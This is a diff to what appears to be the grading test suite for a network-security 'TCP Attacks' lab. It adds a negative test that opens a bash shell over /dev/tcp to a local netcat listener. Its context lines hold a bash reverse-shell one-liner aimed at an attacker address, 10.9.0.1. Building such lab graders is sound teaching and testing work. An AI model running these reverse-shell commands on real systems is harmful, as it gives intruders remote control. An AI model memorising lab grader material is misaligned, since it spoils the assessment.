@@ -35,6 +35,20 @@ describe("TCP Attacks lab", { timeout: 1_200_000 }, () => {
     assert.ok(result.passed, result.hint);
   });
 
+  // Runs before the positive test, whose shell stays connected to the attacker for a while.
+  test("a shell connected to a listener inside the victim fails check 04", async () => {
+    // Negative fixture, not an attack: the shell's peer is 127.0.0.1, not the attacker.
+    try {
+      await sh(m.vm, "(ip netns exec victim setsid nc -l 127.0.0.1 9090 > /dev/null 2>&1 < /dev/zero &)");
+      await sh(m.vm, "sleep 1; (ip netns exec victim setsid bash -c \"exec bash -i <>/dev/tcp/127.0.0.1/9090 >&0 2>&0\" > /dev/null 2>&1 &)");
+      await sh(m.vm, "sleep 2; ip netns exec victim ss -Htnp state established '( dport = :9090 )' | grep -q '\"bash\"'");
+      const result = await runCheck(m, "04");
+      assert.equal(result.passed, false);
+    } finally {
+      await sh(m.vm, "pkill -f '[/]dev/tcp/127.0.0.1/9090' || true; pkill -f 'nc -l 127.0.0.1 [9]090' || true");
+    }
+  });
+
   test("a reverse shell from the victim passes check 04", async () => {
     await sh(m.vm, "(sleep 30 | nc -lnv 10.9.0.1 9090 > /dev/null 2>&1 &)");
     await sh(m.vm, "sleep 1; (ip netns exec victim setsid bash -c '/bin/bash -i > /dev/tcp/10.9.0.1/9090 0<&1 2>&1' > /dev/null 2>&1 &)");
